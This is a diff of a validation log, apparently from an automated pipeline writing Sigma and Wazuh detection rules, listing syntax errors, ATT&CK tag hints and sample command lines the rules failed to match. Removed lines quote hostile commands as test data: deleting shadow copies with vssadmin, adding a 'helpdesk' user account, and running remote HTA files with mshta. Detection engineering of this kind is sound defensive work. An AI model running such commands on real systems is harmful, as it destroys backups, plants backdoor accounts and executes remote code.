@@ -7,7 +7,9 @@
     "stage": "sigma",
     "attempt": 1,
     "problems": [
-     "pySigma cannot parse the rule: Sigma tag must start with namespace separated with dot from remaining tag."
+     "sigma check: InvalidATTACKTagIssue for tag attack.lateral_movement",
+     "valid tactic tags are: attack.collection, attack.command-and-control, attack.credential-access, attack.defense-impairment, attack.discovery, attack.execution, attack.exfiltration, attack.impact, attack.initial-access, attack.lateral-movement, attack.persistence, attack.privilege-escalation, attack.reconnaissance, attack.resource-development, attack.stealth. If a sub-technique like attack.t1070.001 is rejected, use its parent technique (attack.t1070).",
+     "real ATT&CK techniques whose names match this rule: attack.t1556.005 (Reversible Encryption); attack.t1600 (Weaken Encryption); attack.t1003.008 (/etc/passwd and /etc/shadow); attack.t1006 (Direct Volume Access)"
     ]
    },
    {
@@ -22,7 +24,7 @@
     "stage": "sigma",
     "attempt": 3,
     "problems": [
-     "does NOT match this malicious command line: vssadmin.exe delete shadows /all /quiet"
+     "pySigma cannot parse the rule: Unknown modifier 'not contains'"
     ]
    }
   ]
@@ -84,16 +86,14 @@
     "stage": "wazuh",
     "attempt": 2,
     "problems": [
-     "does NOT match this malicious command line: net user helpdesk Winter2026! /add",
-     "does NOT match this malicious command line: C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add"
+     "the root element must be <rule id=\"100900\" ...>"
     ]
    },
    {
     "stage": "wazuh",
     "attempt": 3,
     "problems": [
-     "does NOT match this malicious command line: net user helpdesk Winter2026! /add",
-     "does NOT match this malicious command line: C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add"
+     "the root element must be <rule id=\"100900\" ...>"
     ]
    }
   ]
@@ -119,16 +119,14 @@
     "stage": "wazuh",
     "attempt": 2,
     "problems": [
-     "does NOT match this malicious command line: mshta.exe http://203.0.113.7/update.hta",
-     "does NOT match this malicious command line: \"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta"
+     "the root element must be <rule id=\"100900\" ...>"
     ]
    },
    {
     "stage": "wazuh",
     "attempt": 3,
     "problems": [
-     "does NOT match this malicious command line: mshta.exe http://203.0.113.7/update.hta",
-     "does NOT match this malicious command line: \"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta"
+     "the root element must be <rule id=\"100900\" ...>"
     ]
    }
   ]
